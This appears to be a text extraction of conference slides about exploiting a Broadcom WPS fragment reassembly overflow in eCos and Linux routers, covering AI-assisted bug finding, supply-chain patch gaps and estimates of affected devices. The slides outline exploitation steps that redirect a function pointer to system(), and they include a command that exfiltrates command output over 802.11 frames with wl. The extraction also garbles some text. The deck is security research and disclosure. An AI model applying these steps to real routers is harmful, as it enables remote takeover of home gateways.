@@ -1,0 +1,970 @@
+HEXACON / 2026                                  16­17 OCTOBER 2026
+                                                PARIS, FRANCE
+One Parser, Two Bugs,
+Many Routers
+
+Exploiting Broadcom WiFi Across eCos and Linux
+
+QUENTIN KAISER
+HEXACON / 2026
+DISCLAIMER
+
+   The views expressed in this presentation are my
+   own and do not reflect those of my employer (past,
+   current, or future) or their clients.
+
+                                                                                                                                                                                                                                               2
+HEXACON / 2026  AGENDA
+
+00              01 - AI ASSISTED VULNERABILITY RESEARCH
+                02 - EXPLOITING BROADCOM WIFI ON ECOS
+                03 - PIVOTING ACROSS SOCs
+                04 - EXPLOITING BROADCOM WIFI ON LINUX
+                05 - A STUDY ON SUPPLY CHAIN SECURITY
+                06 - CONCLUSION
+
+                                                         3
+HEXACON / 2026  AI ASSISTED VULNERABILITY
+                RESEARCH
+01
+                Connecting your agents to all kinds of devices without getting owned
+
+                                                                                      4
+HEXACON / 2026
+AI ASSISTED VULNERABILITY RESEARCH
+
+                          https://github.com/ecos-wtf/
+
+                                                                                                                                                                                                                                               5
+HEXACON / 2026
+AI ASSISTED VULNERABILITY RESEARCH
+
+                                    https://ecos.wtf/
+
+                                                                                                     6
+HEXACON / 2026
+AI ASSISTED VULNERABILITY RESEARCH
+
+                                    https://quentinkaiser.be/
+
+                                                                                                                   7
+HEXACON / 2026                      skill-writing                                  ecos-offensive-
+AI ASSISTED VULNERABILITY RESEARCH                                                     research
+                                        skill · What changed                              skill
+Upskilling
+                                                       · What the exploit reveals
+       repos                                           · Why it matters now
+     ecos.wtf
+    advisories
+
+                                                                                                    8
+HEXACON / 2026
+AI ASSISTED VULNERABILITY RESEARCH
+
+Skilled Agents
+
+REVERSER                                         ghidra-rpc
+
+                                    ecos-offensive-security-research
+
+                                                                  · What changed
+                                                                  · What the exploit reveals
+                                                                  · Why it matters now
+
+                                                                                              9
+HEXACON / 2026
+AI ASSISTED VULNERABILITY RESEARCH
+
+Skilled Agents
+
+VULNERABILITY                                    ghidra-rpc
+ RESEARCHER                         ecos-offensive-security-research
+
+                                                  fp-check
+                                          audit-context-building
+
+                                                  c-review
+
+                                                                      10
+HEXACON / 2026
+AI ASSISTED VULNERABILITY RESEARCH
+
+Skilled Agents
+
+EXPLOIT WRITER                                   ghidra-rpc
+                                    ecos-offensive-security-research
+
+                                                  fp-check
+                                              modern-python
+
+                                                                      11
+HEXACON / 2026
+AI ASSISTED VULNERABILITY RESEARCH
+
+Collaborating Agents
+
+FIRMWARE            GHIDRA                      CANDIDATE           EXPLOIT
+                    PROJECT                        BUGS              CHAIN
+
+          REVERSER                      VULN               EXPLOIT
+                                    RESEARCHER             WRITER
+
+                                                                             12
+HEXACON / 2026                          FTDI32     UART
+AI ASSISTED VULNERABILITY RESEARCH  USB-to-Serial
+                                                     LAN     TARGET
+Strapped Agents                       Ethernet     Ethernet
+                                    USB Adapter
+                        EXPLOIT                       AP
+                        WRITER      Alfa Wireless
+                       NixOS VM     USB Adapter
+
+                           Host
+
+                                                                     13
+HEXACON / 2026
+AI ASSISTED VULNERABILITY RESEARCH
+
+Environment Variables
+
+· harness: codex
+
+· model: gpt-5.6-Sol (Trusted Access ·foWrhaCt cyhbanegerd(TAC) Approved)
+
+· thinking level: high              · What the exploit reveals
+
+                                    · Why it matters now
+
+                                                                           14
+HEXACON / 2026
+AI ASSISTED VULNERABILITY RESEARCH
+
+Findings
+
+· DHCPv6 DoS
+
+· FTPLite DoS
+
+· HTTP overflows (re-discovered issues I reported in 2021)
+
+· WebSocket overflow (re-discovered "Cable Haunt")
+
+· SSH unauth stack overflow         · What changed
+· UPnP response overflows           · What the exploit reveals
+                                    · Why it matters now
+
+· 802.11 WPS EAP Fragment Reassembly overflow
+
+·...
+
+                                                                15
+HEXACON / 2026
+AI ASSISTED VULNERABILITY RESEARCH
+
+Findings
+
+· DHCPv6 DoS
+
+· FTPLite DoS
+
+· HTTP overflows (re-discovered issues I reported in 2021)
+
+· WebSocket overflow (re-discovered "Cable Haunt")
+
+· SSH unauth stack overflow         · What changed
+· UPnP response overflows           · What the exploit reveals
+                                    · Why it matters now
+
+· 802.11 WPS EAP Fragment Reassembly overflow
+
+·...
+
+                                                                16
+HEXACON / 2026
+AI ASSISTED VULNERABILITY RESEARCH
+
+Cost
+
+                                    · What changed
+                                    · What the exploit reveals
+                                    · Why it matters now
+
+                                                                                                                                                    17
+HEXACON / 2026
+AI ASSISTED VULNERABILITY RESEARCH
+
+Actual Cost
+
+                    103 · What changed
+                                                                               · What the exploit reveals
+                                                                               · Why it matters now
+
+                                                                                                                                                                                                                                             18
+HEXACON / 2026  EXPLOITING BROADCOM WIFI
+                ON ECOS
+02
+                From fragmented packets to RCE
+
+                                                19
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON ECOS
+
+Broadcom's 802.11 design
+
+                                      Ethernet frames over UDP WPSM
+                                                                           WPS/WSC
+
+802.11 radio  interrupt  Broadcom wl  Broadcom events EAPD
+MAC / PHY                driver       EAPOL / p·aWckheattschangemdultiplexer
+
+                                                 · What the exploit reveals         nas_wksp
+                                                 · Why it matters now               NAS/EAPOL/
+                                                                                    RADIUS
+                                                          Ethernet frames over UDP
+
+                                                                                                20
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON ECOS
+
+Broadcom's 802.11 design
+
+                                      Ethernet frames over UDP WPSM
+                                                                           WPS/WSC
+
+802.11 radio  interrupt  Broadcom wl  Broadcom events EAPD
+MAC / PHY                driver       EAPOL / p·aWckheattschangemdultiplexer
+
+                                                 · What the exploit reveals         nas_wksp
+                                                 · Why it matters now               NAS/EAPOL/
+                                                                                    RADIUS
+                                                          Ethernet frames over UDP
+
+                                                                                                21
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON ECOS
+
+A Primer on WPS / WSC
+
+                   Beacon (WSC IE)
+              Probe Request (WSC IE)
+              Probe Response (WSC IE)
+          Authentication Request (WSC IE)
+          Authentication Response (WSC IE)
+          Association Request (WSC IE)
+          Association Response (WSC IE)
+
+Enrollee                                    Registrar / AP
+
+                                                                                22
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON ECOS
+
+The 8-Way Handshake
+
+                     EAPOL-Start
+              EAPOL-Request/Identity
+              EAPOL-Response/Identity
+
+                 EAP-Request (Start)
+                EAP-Response (M1)
+
+                  EAP-Request (M2)
+                           ...
+
+          EAP-Request (M8, credentials)
+
+Enrollee                                 Registrar / AP
+
+                                                                             23
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON ECOS
+
+The Bug
+
+                                  · What changed
+                                  · What the exploit reveals
+                                  · Why it matters now
+
+                                                                                                                                                  25
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON ECOS
+
+The Bug
+
+                                  · What changed
+                                  · What the exploit reveals
+                                  · Why it matters now
+
+                                                                                                                                                  26
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON ECOS
+
+The Bug
+
+                                  · What changed
+                                  · What the exploit reveals
+                                  · Why it matters now
+
+                                                                                                                                                  27
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON ECOS
+
+Memory Layout
+
+                                                                                                                                                                                                                                             28
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON ECOS
+
+Memory Layout
+
+                                                                                                                                                                                                                                             29
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON ECOS
+
+Memory Layout
+
+                                                                                                                                                                                                                                             30
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON ECOS
+
+Target Primitives
+
+· Arbitrary write by controlling total_received
+
+· Arbitrary read by modifying next_frag_to_send
+
+· Arbitrary execution by hijacking pa··rsWWehh_aattmtchheasneggxepdoloirt rseveeanlsd_data
+function pointers
+                                  · Why it matters now
+
+                                                                                            31
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON ECOS
+
+Target Primitives - Limitations
+
+· We don't know where we are yet
+· Next fragment+0x9 must start with ·vWahliadt chWangSeCd "op-code" (0x04-0x0F)
+· Arbitrary write always lie after frags·_Wrheatcteheivexepdloit reveals
+
+                                                                               · Why it matters now
+
+                                                                                                                                                                                                                                             32
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON ECOS
+
+Exploitation Strategy
+
+1. Use calibration infoleak to leak our address relative to the
+    WPS state object
+
+2. Use calibrated infoleak to leak the WPS state absolute address
+    from self-referential pointer fields (··nWWehhxaattt tc_hhfearneagxepgdlo_it treove_aslsend)
+
+3. Hijack execution by overwriting sen·dW_hdy iat mtaattefrus nnocwtion pointer
+    with our shellcode address
+
+                                                                                                                                                                                                                                             33
+HEXACON / 2026
+CALIBRATION DISCLOSURE
+
+                                                                                                                                                                                                                                             34
+HEXACON / 2026
+CALIBRATION DISCLOSURE
+
+                                                                                                                                                                                                                                             35
+HEXACON / 2026
+CALIBRATION DISCLOSURE
+
+                                                                                                                                                                                                                                             36
+HEXACON / 2026
+CALIBRATION DISCLOSURE
+
+                                                                                                                                                                                                                                             37
+HEXACON / 2026
+CALIBRATION DISCLOSURE
+
+                                                                                                                                                                                                                                             38
+HEXACON / 2026
+CALIBRATION DISCLOSURE
+
+                                                                                                                                                                                                                                             39
+HEXACON / 2026
+CALIBRATION DISCLOSURE
+
+                                                                                                                                                                                                                                             40
+HEXACON / 2026
+CALIBRATION DISCLOSURE
+
+                                                                                                                                                                                                                                             41
+HEXACON / 2026
+CALIBRATION DISCLOSURE
+
+                                                                                                                                                                                                                                             42
+HEXACON / 2026
+CALIBRATION DISCLOSURE
+
+                                                                                                                                                                                                                                             43
+HEXACON / 2026
+CALIBRATION DISCLOSURE
+
+                                                                                                                                                                                                                                             44
+HEXACON / 2026
+CALIBRATION DISCLOSURE
+
+                                                                                                                                                                                                                                             45
+HEXACON / 2026
+CALIBRATION DISCLOSURE
+
+                                                                                                                                                                                                                                             46
+HEXACON / 2026
+CALIBRATION DISCLOSURE
+
+                                                                                                                                                                                                                                             47
+HEXACON / 2026
+CALIBRATION DISCLOSURE
+
+                                                                                                                                                                                                                                             48
+HEXACON / 2026
+CALIBRATION DISCLOSURE
+
+                                                                                                                                                                                                                                             49
+HEXACON / 2026
+CALIBRATED DISCLOSURE
+
+                                                                                                                                                                                                                                             50
+HEXACON / 2026
+CALIBRATED DISCLOSURE
+
+                                                                                                                                                                                                                                             51
+HEXACON / 2026
+CALIBRATED DISCLOSURE
+
+                                                                                                                                                                                                                                             52
+HEXACON / 2026
+CALIBRATED DISCLOSURE
+
+                                                                                                                                                                                                                                             53
+HEXACON / 2026
+CALIBRATED DISCLOSURE
+
+                                                                                                                                                                                                                                             54
+HEXACON / 2026
+CALIBRATED DISCLOSURE
+
+                                                                                                                                                                                                                                             55
+HEXACON / 2026
+CALIBRATED DISCLOSURE
+
+                                                                                                                                                                                                                                             56
+HEXACON / 2026
+CALIBRATED DISCLOSURE
+
+                                                                                                                                                                                                                                             57
+HEXACON / 2026
+CALIBRATED DISCLOSURE
+
+                                                                                                                                                                                                                                             58
+HEXACON / 2026
+CALIBRATED DISCLOSURE
+
+                                                                                                                                                                                                                                             59
+HEXACON / 2026
+CALIBRATED DISCLOSURE
+
+                                                                                                                                                                                                                                             60
+HEXACON / 2026
+CALIBRATED DISCLOSURE
+
+                                                                                                                                                                                                                                             61
+HEXACON / 2026
+CALIBRATED DISCLOSURE
+
+                                                                                                                                                                                                                                             62
+HEXACON / 2026
+CALIBRATED DISCLOSURE
+
+                                                                                                                                                                                                                                             63
+HEXACON / 2026
+CALIBRATED DISCLOSURE
+
+                                                                                                                                                                                                                                             64
+HEXACON / 2026
+CALIBRATED DISCLOSURE
+
+                                                                                                                                                                                                                                             65
+HEXACON / 2026
+CALIBRATED DISCLOSURE
+
+                                                                                                                                                                                                                                             66
+HEXACON / 2026
+CALIBRATED DISCLOSURE
+
+                                                                                                                                                                                                                                             67
+HEXACON / 2026
+CALIBRATED DISCLOSURE
+
+                                                                                                                                                                                                                                             68
+HEXACON / 2026
+EXECUTION HIJACKING
+
+                                                                                                                                                                                                                                             69
+HEXACON / 2026
+EXECUTION HIJACKING
+
+                                                                                                                                                                                                                                             70
+HEXACON / 2026
+EXECUTION HIJACKING
+
+                                                                                                                                                                                                                                             71
+HEXACON / 2026
+EXECUTION HIJACKING
+
+                                                                                                                                                                                                                                             72
+HEXACON / 2026
+EXECUTION HIJACKING
+
+                                                                                                                                                                                                                                             73
+HEXACON / 2026
+EXECUTION HIJACKING
+
+                                                                                                                                                                                                                                             74
+HEXACON / 2026
+EXECUTION HIJACKING
+
+                                                                                                                                                                                                                                             75
+HEXACON / 2026
+EXECUTION HIJACKING
+
+                                                                                                                                                                                                                                             76
+HEXACON / 2026
+EXECUTION HIJACKING
+
+                                                                                                                                                                                                                                             77
+HEXACON / 2026
+EXECUTION HIJACKING
+
+                                                                                                                                                                                                                                             78
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON ECOS
+
+Demo
+
+                                  · What changed
+                                  · What the exploit reveals
+                                  · Why it matters now
+
+                                                                                                                                                  79
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON ECOS
+
+Demo
+
+                                  · What changed
+                                  · What the exploit reveals
+                                  · Why it matters now
+
+                                                                                                                                                  04
+HEXACON / 2026  PIVOTING ACROSS SOC FAMILIES
+
+03              Wait, is this a BCM3390 ?
+
+                                              81
+HEXACON / 2026
+PIVOTING ACROSS SOC FAMILIES
+
+            What do you mean "addiction" ?
+
+                                                                                                                                                                                                                                             82
+HEXACON / 2026
+PIVOTING ACROSS SOC FAMILIES
+
+                              CONFIRMED                     ???
+                                                      TECHNICOLOR
+NETGEAR                       NETGEAR       ASKEY
+CG3100                        CG3700       TCG3000        TC7210
+
+BCM3380 BCM3383 BCM3384                                 BCM3390
+
+                              SINGLE ECOS  DUAL ECOS  ECOS +LINUX
+
+                                                                   83
+HEXACON / 2026
+PIVOTING ACROSS SOC FAMILIES
+
+Broadcom's bug porting
+
+                                       Ethernet frames over UDP wps_monitor
+                                                                            WPS/WSC
+
+802.11 radio  interrupt  Broadcom      Broadcom events eapd
+MAC / PHY                wl.ko kernel  EAPOL / p·aWckheattschangemdultiplexer
+                         module
+                                                  · What the exploit reveals
+                                                  · Why it matters now               nas
+                                                                                     NAS/EAPOL/
+                                                           Ethernet frames over UDP  RADIUS
+
+                                                                                                 84
+HEXACON / 2026
+PIVOTING ACROSS SOC FAMILIES
+
+Broadcom's bug porting
+
+                                       Ethernet frames over UDP wps_monitor
+                                                                            WPS/WSC
+
+802.11 radio  interrupt  Broadcom      Broadcom events eapd
+MAC / PHY                wl.ko kernel  EAPOL / p·aWckheattschangemdultiplexer
+                         module
+                                                  · What the exploit reveals
+                                                  · Why it matters now               nas
+                                                                                     NAS/EAPOL/
+                                                           Ethernet frames over UDP  RADIUS
+
+                                                                                                 85
+HEXACON / 2026
+PIVOTING ACROSS SOC FAMILIES
+
+BCM3380 BCM3383 BCM3384               BCM3390        BCM63xx         BCM68xx
+                                                     BCM65xx
+
+SINGLE ECOS                   DUAL ECOS ECOS +LINUX           LINUX
+
+                              DOCSIS                 xDSL/vDSL2      xPON
+
+                                      CONFIRMED
+
+                                                                              86
+HEXACON / 2026
+PIVOTING ACROSS SOC FAMILIES
+
+BCM3380 BCM3383 BCM3384                BCM3390       BCM63xx         BCM68xx
+                                                     BCM65xx
+
+SINGLE ECOS                   DUAL ECOS ECOS +LINUX           LINUX
+
+                              COAXIAL                COPPER          FIBER
+
+                                       CONFIRMED
+
+                                                                              87
+HEXACON / 2026  EXPLOITING BROADCOM WIFI
+                ON LINUX
+04
+                From fragmented packets to RCE, again
+
+                                                       88
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON LINUX
+
+LINUX SITREP
+
+· All observed binaries are NX, non-PIE
+
+· All binaries built for either ARM LE 3·2WhoatrchMangIePdS BE 32
+
+· libc or uclibc is PIE in all cases  · What the exploit reveals
+
+                                      · Why it matters now
+
+                                                                   89
+HEXACON / 2026
+
+EXPLOITING BROADCOM WIFI ON LINUX
+
+LINUX SITREP / ARM
+
+· On ARM, system@PLT is fixed so we don't need ASLR bypass
+· Exploit steps:
+
+   1. leak WPS state offsets
+   2. put system@PLT fixed address into send_data
+   3. $a0 is user controlled through W· SWChatpchaacngkeedt
+
+                                                                               · What the exploit reveals
+
+   4. trigger send_data -> system($r0·)Why it matters now
+
+   ARM controls system(r0) through a command encoded in the
+   frame/MAC prefix;
+
+                                                                                                                                                                                                                                             90
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON LINUX
+
+LINUX SITREP / MIPS
+
+· On MIPS, things are a bit more complex due to $gp
+
+· Exploit steps:
+
+1. leak printf GOT entry
+
+2. resolve libc base from printf address
+
+3. resolve system from libc base · What changed
+                                   · What the exploit reveals
+4. place system in send_data       · Why it matters now
+
+5. Trigger send_data -> system($a0)
+
+MIPS controls system($a0) through an attacker-selected pointer
+to a command buffer staged in the corrupted WPS state.
+
+                                                                                                                                                                                                                                             91
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON LINUX
+
+Abusing wl to get a shell over 802.11
+
+· wl can be called from the command line to send arbitrary packets
+   over 802.11.
+
+· We can use that to send stdout ove··rWW8hh0aatt2tchh.1eane1gxepdloit reveals
+· Side note: the presence of wl makes· Wthhyeit mwahtteorslneowvuln wormable 
+
+                                                                                                                                                                                                                                             92
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON LINUX
+
+Abusing wl to get a shell over 802.11
+
+1. Hex encode your stdout/stderr
+
+h=$( ( id ) 2>&1 | hexdump -n64 -ve 1/1\ \"%02x\");
+
+2. Send it                         · What changed
+
+                                   · What the exploit reveals
+
+wl -i wlan0 actframe ff:ff:ff:ff:·fWf:hfyfit matters now
+
+"\x7f\x02\x00\x00XOUT"$h 11 50
+
+00:01:02:03:04:05
+
+                                                               93
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON LINUX
+
+Demo
+
+                                   · What changed
+                                   · What the exploit reveals
+                                   · Why it matters now
+
+                                                                                                                                                   94
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON LINUX
+
+Demo
+
+                                   · What changed
+                                   · What the exploit reveals
+                                   · Why it matters now
+
+                                                                                                                                                   04
+HEXACON / 2026
+EXPLOITING BROADCOM WIFI ON LINUX
+
+Reliability over Long Distance / Noisy RF
+
+Observation under weak RF Root Cause                           Mitigation
+
+AP discovery was        The original 0.75-second passive was too Increased passive discovery to
+intermittent
+                        short                                  10­12 seconds
+
+WPS Expanded request    Every copy we captured was already     Accepted Retry-bit frames and
+appeared to be missing
+                        marked with 802.11 Retry bit, and our  deduplicated complete EAP
+WPS entry sometimes
+stalled                 receiver discarded all Retry-b·itWfrhaamt cehsanged messages instead
+
+                        The one-shot EAPOL-Start or·IdWehnattittyhe exploitAredvdeeadls bounded retransmission
+                                           · Why it matters noowf EAPOL-Start and the last
+                        response was lost
+
+                                                               Identity response
+
+The exploit stalled after the The approximately 1,800-byte second WPS Added MAC fragmentation and
+
+first WPS fragment ACK  fragment was carried as two            used four 500-byte air frames
+
+                        approximately 1,000-byte 802.11
+
+                        fragments; the AP never completed MAC
+
+                        reassembly                                                                              96
+HEXACON / 2026
+FUN FACT
+
+NOTIFYING BROADCOM
+
+                                                                             July 27th 2026
+
+Thank you for your above-cited report. This report is based on
+Broadcom's 18.1 SDK release.
+
+Broadcom has known about this specific vulnerability for a long
+
+time; other external entities have also reported it to us. For several
+
+years, Broadcom has been offering its customers update·dWsohfattwcahraenged
+that lacks this vulnerability.
+                                · What the exploit reveals
+
+                                · Why it matters now
+
+In particular, the WPS implementation in this old software package
+
+(based on WPS Monitor) was obsoleted several years ago and
+
+replaced starting in 2018 by a new implementation based on
+
+HostAPD and WPA Supplicant.
+
+                                                                                             97
+HEXACON / 2026  A STUDY ON SUPPLY CHAIN
+                SECURITY
+05
+                Everyone gets a bug
+
+                                         98
+HEXACON / 2026
+A STUDY ON SUPPLY CHAIN SECURITY
+
+Bug Supply
+
+                                  · What changed
+                                  · What the exploit reveals
+                                  · Why it matters now
+
+                                                                                                                                                  99
+HEXACON / 2026
+A STUDY ON SUPPLY CHAIN SECURITY
+
+Impact in Belgium
+
+ISP       Internet Subscribers    Estimated Affected Basis
+Proximus  2.318.000               Gateways
+
+                                  850.000  BBOX 3, BBOX3V+
+
+VOO (legacy fleet) ~500.000       500.000             Netgear CG3100, Netgear CG3700,
+                                  210.000  · What chaTnegcehdnicolor TC7210, CGA4233
+Orange Belgium ~547.000           ?        · What theAeSxKpElYoiTt CreGv3e0al0s0
+
+Telenet   ~1.758.000                       · Why it matters now
+
+                                                      F@ST3896LG (TBC), F@ST5685LGB (TBC)
+
+          So at least 1.5 million affected devices ?
+
+                                                                                                                                                                                                       10
+                                                                                                                                                                                                         0
+HEXACON / 2026
+A STUDY ON SUPPLY CHAIN SECURITY
+
+Passive War Driving in Paris <3
+
+SSID           ISP       Status       Model                                                   SoC
+Bbox-XXXXXXXX  Bouygues  Patched                                                              BCM68572
+Livebox-XXXX   Orange    Patched      Sagemcom F5696b                                         BCM68881
+Livebox-XXXX   Orange    Patched      Sagemcom Fast5698_OFR                                   BCM6752
+Livebox-XXXX   Orange    Patched      Sercomm WiFi 6 Repeater                                 BCM68360
+Livebox-XXXX   Orange    Not Patched  Sagemco··mWWFhhaaasttttc5hh6ea7ne0gxe_pdOloFitRreveals  BCM68380
+SFR_XXXX       SFR       Not Patched  Sagemco·mWFhaysit5m6a5t6te_rOs FnRow                    BCM63168
+
+                                      NB6VAC-FXC-r0, NB6VAC-FXC-r1
+
+                                                                                                        101
+HEXACON / 2026
+A STUDY ON SUPPLY CHAIN SECURITY
+
+Impact Worldwide
+
+· Hard to measure precisely without access to devices for
+
+confirmation
+
+· I guesstimate low hundred million if every ISP out there acted as
+
+recklessly as Belgian ones ?      · What changed
+
+· I'm releasing a toolkit so we can col··leWWchhtyaitivtthmeealetytxeprplsoneitorrwefvoearlsm this
+
+assessment 
+
+https://github.com/qkaiser/broadcom-wps
+
+                                                                                                    102
+HEXACON / 2026
+A STUDY ON SUPPLY CHAIN SECURITY
+
+Pushing Patches Downstream (Good)
+
+201x                  2018
+OEM introduce device  Broadcom notify OEMs
+                      re hostapd
+
+                      · What changed              2026
+                      · What the exploit reveals  you are good
+                      · Why it matters now
+
+                               202?
+                               OEM ack Broadcom
+
+                                                                103
+HEXACON / 2026
+A STUDY ON SUPPLY CHAIN SECURITY
+
+Pushing Patches Downstream (Bad)
+
+201x                  2018
+OEM introduce device  Broadcom notify OEMs
+                      re hostapd
+
+                         · What changed              2026
+                         · What the exploit reveals  you are not good
+                         · Why it matters now
+                                                                                       104
+                      2018
+                      OEM ignores Broadcom
+HEXACON / 2026
+A STUDY ON SUPPLY CHAIN SECURITY
+
+Pushing Patches Downstream (Ugly)
+
+201x                  2018
+OEM introduce device  Broadcom notify OEMs
+                      re hostapd
+
+                                            · What changed              2026
+                                            · What the exploit reveals  you are f*cked
+                                            · Why it matters now
+                                                                                                          105
+                      2017
+                      OEM marks device EOL
+HEXACON / 2026  CONCLUSION
+
+06              Same old same old
+
+                                   106
+HEXACON / 2026
+CONCLUSION
+
+What did we learn ?
+
+01 Security through Complexity is Dead
+02 Support Windows Discrepancies are Attacker Opportunities
+03 Tech Debt will be Collected ­ By whom ?
+
+                                                                                                                                                                                                                                            107
+QUESTIONS?                              QUENTIN KAISER
+
+INCENDIARY DMs CAN BE SENT TO @QKAISER  @qkaiser
+                                        quentin@konkretesec.com
+HEXACON / 2026                          github.com/qkaiser
+
